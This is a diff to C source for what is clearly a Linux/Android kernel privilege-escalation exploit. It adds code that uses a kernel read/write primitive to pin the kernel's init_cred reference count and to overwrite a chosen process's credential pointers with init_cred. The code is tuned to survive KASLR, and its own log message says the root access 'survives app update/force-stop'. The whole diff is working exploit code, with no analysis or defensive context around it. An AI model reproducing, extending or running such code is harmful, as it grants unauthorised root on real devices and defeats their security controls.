@@ -51,6 +51,7 @@ static struct gl_profile g_profile;
 
 #define INIT_TASK (g_profile.addr.init_task)
 #define PI_TASK (g_profile.addr.pi_task)
+#define INIT_CRED (g_profile.addr.init_cred)
 #define INIT_TASK_TASKS (INIT_TASK + g_profile.layout.task_tasks_off)
 #define TASK_TASKS_OFF (g_profile.layout.task_tasks_off)
 #define TASK_REAL_CRED_OFF (g_profile.layout.task_real_cred_off)
@@ -136,6 +137,7 @@ static int root_listener = -1;
 static int bind_listener = -1;
 static int lm_listener = -1;
 static int g_krw_fd = -1;
+static int g_init_cred_pinned = -1;
 static int g_stamp_offset = -1;
 static int g_stamp_hit = -1;
 static unsigned g_stamp_probes;
@@ -1469,6 +1471,52 @@ static int restore_selinux_enforcing(int fd) {
     return 0;
 }
 
+static int pin_init_cred_usage(int fd) {
+    if (!kernel_ptr(INIT_CRED)) {
+        bad("profile has no valid init_cred address");
+        return 0;
+    }
+    uint32_t usage = 0;
+    if (!kernel_read_u32(fd, INIT_CRED, &usage)) {
+        bad("cannot read init_cred usage at 0x%llx", GL_A(INIT_CRED));
+        return 0;
+    }
+    if (usage >= 0x40000000u) {
+        good("init_cred usage already pinned 0x%08x", usage);
+        return 1;
+    }
+    uint32_t pinned = 0x40000000u;
+    if (kernel_write_data(fd, INIT_CRED, &pinned, sizeof(pinned), 0x20) !=
+        (ssize_t)sizeof(pinned)) {
+        bad("cannot pin init_cred usage at 0x%llx", GL_A(INIT_CRED));
+        return 0;
+    }
+    uint32_t after = 0;
+    if (!kernel_read_u32(fd, INIT_CRED, &after) || after < 0x40000000u) {
+        bad("init_cred usage readback 0x%08x", after);
+        return 0;
+    }
+    good("init_cred usage pinned 0x%08x -> 0x%08x", usage, after);
+    return 1;
+}
+
+static int swap_task_to_init_cred(int fd, gl_word task) {
+    if (!kernel_ptr(INIT_CRED))
+        return 0;
+    gl_word creds[2] = {INIT_CRED, INIT_CRED};
+    if (kernel_write_data(fd, task + TASK_REAL_CRED_OFF, creds, sizeof(creds),
+                          CRED_WINDOW) != (ssize_t)sizeof(creds))
+        return 0;
+    gl_word verify[2] = {0, 0};
+    if (kernel_read_once(fd, task + TASK_REAL_CRED_OFF, verify, sizeof(verify)) !=
+            (ssize_t)sizeof(verify) ||
+        verify[0] != INIT_CRED || verify[1] != INIT_CRED) {
+        bad("init_cred swap readback 0x%llx/0x%llx", GL_A(verify[0]), GL_A(verify[1]));
+        return 0;
+    }
+    return 1;
+}
+
 static int patch_task_credentials(int fd, gl_word task, uint32_t uid, uint32_t gid) {
     gl_word real_cred = 0, cred = 0;
     if (!kernel_read_word(fd, task + TASK_REAL_CRED_OFF, &real_cred) ||
@@ -1677,6 +1725,11 @@ static int validate_loaded_profile(char *error, size_t error_size) {
          SELINUX_ENFORCING - g_profile.addr.kernel_image_base < g_profile.analysis.kernel_size)) {
         snprintf(error, error_size, "profile selinux_enforcing %llx is not a .bss address",
                  GL_A(SELINUX_ENFORCING));
+        return 0;
+    }
+    if (INIT_CRED != 0 && !kernel_ptr(INIT_CRED)) {
+        snprintf(error, error_size, "profile init_cred %llx is not a kernel pointer",
+                 GL_A(INIT_CRED));
         return 0;
     }
     return 1;
@@ -1902,6 +1955,8 @@ static int relocate_profile_for_kaslr(void) {
     good("kaslr slide 0x%llx", (unsigned long long)slide);
     g_profile.addr.init_task += slide;
     g_profile.addr.pi_task += slide;
+    if (g_profile.addr.init_cred)
+        g_profile.addr.init_cred += slide;
     g_profile.addr.ashmem_fops += slide;
     g_profile.addr.ashmem_misc_fops += slide;
     g_profile.addr.ashmem_open += slide;
@@ -2077,6 +2132,17 @@ static int root_task_by_pid(int fd, pid_t pid) {
     if (!task) {
         bad("cannot find task pid %d in task list", (int)pid);
         return 0;
+    }
+    if (kernel_ptr(INIT_CRED)) {
+        if (g_init_cred_pinned < 0)
+            g_init_cred_pinned = pin_init_cred_usage(fd);
+        if (g_init_cred_pinned && swap_task_to_init_cred(fd, task)) {
+            good("pid %d credentials swapped to init_cred (survives app update/force-stop)",
+                 (int)pid);
+            return 1;
+        }
+        bad("init_cred swap unavailable for pid %d, falling back to in-place credentials",
+            (int)pid);
     }
     gl_word cred = 0;
     uint32_t identity[CRED_IDENTITY_WORDS] = {0};
